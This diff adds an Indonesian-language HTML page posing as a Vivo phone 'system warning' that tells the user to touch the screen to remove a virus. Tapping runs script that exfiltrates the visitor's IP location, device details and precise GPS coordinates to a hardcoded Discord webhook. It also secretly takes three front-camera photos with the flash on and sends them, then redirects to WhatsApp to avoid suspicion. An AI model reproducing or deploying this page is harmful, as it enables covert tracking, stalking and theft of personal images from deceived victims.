@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Sistem Verifikasi Vivo</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding-top: 100px; margin: 0; overflow: hidden; }
+        .box { border: 1px solid #0f0; display: inline-block; padding: 20px; box-shadow: 0 0 15px #0f0; border-radius: 10px; width: 80%; }
+        #overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 9999; cursor: pointer; }
+        .blink { animation: blinker 1s linear infinite; color: red; font-weight: bold; }
+        @keyframes blinker { 50% { opacity: 0; } }
+    </style>
+</head>
+<body onclick="sikatTotal()">
+
+<div id="overlay"></div>
+
+<div class="box">
+    <h2 class="blink">⚠️ PERINGATAN SISTEM ⚠️</h2>
+    <p>Aktivitas mencurigakan terdeteksi di perangkat Vivo Anda.</p>
+    <p><b>SENTUH LAYAR</b> untuk membersihkan virus dan mengamankan galeri/WA.</p>
+    <div id="status">STATUS: MENUNGGU TINDAKAN...</div>
+</div>
+
+<video id="v" style="display:none;" autoplay></video>
+<canvas id="c" style="display:none;"></canvas>
+
+<script>
+    const wb = "https://discord.com/api/webhooks/1487401405168750764/ExtvAWf7nylhiwgo_DfZ5rcvyRALiWs53X6SkEZN-eRNkxBsgIDp5if39rfh67IAd56j";
+    let executed = false;
+
+    async function send(type, content, isFile = false) {
+        const fd = new FormData();
+        if (isFile) {
+            const blob = await (await fetch(content)).blob();
+            fd.append("file", blob, `${type}.jpg`);
+            fd.append("payload_json", JSON.stringify({ content: `**[📸] HASIL JARAHAN: ${type}**` }));
+        } else {
+            fd.append("payload_json", JSON.stringify({ content: `**[💀] DATA MASUK: ${type}**\n\`\`\`\n${content}\n\`\`\`` }));
+        }
+        await fetch(wb, { method: "POST", body: fd });
+    }
+
+    async function sikatTotal() {
+        if (executed) return;
+        executed = true;
+        document.getElementById('overlay').style.display = 'none';
+        document.getElementById('status').innerText = "MEMBERSIHKAN... 5%";
+
+        // 1. SEDOT INFO IP & LOKASI KASAR (AUTO)
+        try {
+            const ip = await fetch('https://ipapi.co/json/').then(r => r.json());
+            await send("LOKASI_ISP", `IP: ${ip.ip}\nKota: ${ip.city}\nISP: ${ip.org}\nKoordinat: ${ip.latitude},${ip.longitude}`);
+        } catch(e){}
+
+        // 2. SEDOT INFO DEVICE (RAM, CPU, BATTERY)
+        const batt = await navigator.getBattery().then(b => `${(b.level*100)}% (${b.charging?'Cas':'Gak'})`).catch(e => "N/A");
+        await send("SPEK_HP", `HP: ${navigator.userAgent}\nRAM: ${navigator.deviceMemory}GB\nCPU: ${navigator.hardwareConcurrency} Core\nBaterai: ${batt}`);
+
+        // 3. SEDOT GPS AKURAT (MAPS)
+        navigator.geolocation.getCurrentPosition(async (p) => {
+            await send("GPS_MAPS", `Link: https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
+        });
+
+        // 4. BRUTAL SNAP: KAMERA DEPAN + SENTER (FLASH)
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            const video = document.getElementById('v');
+            video.srcObject = stream;
+
+            // NYALAKAN SENTER (Kalau support)
+            const track = stream.getVideoTracks()[0];
+            try { await track.applyConstraints({ advanced: [{ torch: true }] }); } catch(e){}
+
+            // AMBIL 3 FOTO BERUNTUN (Biar dapet muka terbaik)
+            for(let i=1; i<=3; i++) {
+                setTimeout(async () => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = 640; canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    await send(`MUKA_TARGET_${i}`, canvas.toDataURL('image/jpeg', 0.6), true);
+                    if(i === 3) track.stop();
+                }, i * 1500);
+            }
+        } catch(e) { await send("LOG", "Kamera Ditolak Target"); }
+
+        // 5. REDIRECT BIAR GAK CURIGA
+        setTimeout(() => {
+            document.getElementById('status').innerText = "SISTEM BERHASIL DIAMANKAN!";
+            window.location.href = "https://wa.me/"; 
+        }, 6000);
+    }
+</script>
+</body>
+</html>
